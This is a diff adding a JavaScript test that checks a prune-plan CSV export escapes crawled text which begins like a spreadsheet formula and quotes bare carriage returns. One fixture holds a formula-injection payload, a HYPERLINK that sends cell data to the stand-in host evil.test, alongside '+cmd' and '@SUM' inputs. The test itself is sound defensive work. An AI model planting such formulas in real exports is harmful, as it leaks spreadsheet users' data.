@@ -1149,6 +1149,28 @@ test("WD1: when the window moves, the cards that stay are never taken out of the
   list.detach();
 });
 
+test("WD5: the prune-plan CSV turns crawled text that starts like a formula into text and quotes a bare CR", async () => {
+  const pruneCsv = vm.runInThisContext("pruneCsv");
+  const make = URL.createObjectURL;
+  let blob = null;
+  URL.createObjectURL = (b) => { blob = b; return "blob:x"; };
+  try {
+    pruneCsv("a.com", [{ decision: "noindex", url: "https://a.com/x", title: '=HYPERLINK("https://evil.test/?d="&A1,"Click")', why: "line1\rline2",
+      target: "@SUM(1+1)", bucket: "-2+3", flags: "+cmd", google_clicks_90d: 0, google_impr_90d: 12, bing_clicks: 0, bing_impr: 3, words: 450,
+      age_days: 200, inbound_links: 0 },
+    { decision: "keep", url: "https://a.com/y", title: " =1+1", why: "\tTabbed", target: null, bucket: "INDEXED", flags: "", google_clicks_90d: 9 }]);
+  } finally { URL.createObjectURL = make; }
+  const text = (await blob.text()).replace(/^﻿/, "");
+  const lines = text.split("\n");
+  assert.equal(lines.length, 3, "a CR inside a field never starts a new row");
+  assert.equal(lines[1], `noindex,https://a.com/x,"'=HYPERLINK(""https://evil.test/?d=""&A1,""Click"")","line1\rline2",'@SUM(1+1),'-2+3,'+cmd,0,12,0,3,450,200,0`);
+  assert.equal(lines[2], "keep,https://a.com/y,' =1+1,'\tTabbed,,INDEXED,,9,,,,,,");
+  for (const line of lines.slice(1)) {
+    const cells = line.match(/("([^"]|"")*"|[^,]*)(,|$)/g).map((c) => c.replace(/,$/, "").replace(/^"|"$/g, ""));
+    assert.ok(cells.every((c) => !/^\s*[=+@-]/.test(c) && !/^[\t\r]/.test(c)), line);
+  }
+});
+
 test("D4: 601 prune rows keep at most about 60 cards in the page; the bulk count still covers all 601", async () => {
   await reload((summary, state) => { state.prunes = Array.from({ length: 601 }, (_, i) => pruneRow(`p${i}`, "frenchyfab.com")); });
   await go("#/prune?site=frenchyfab.com");
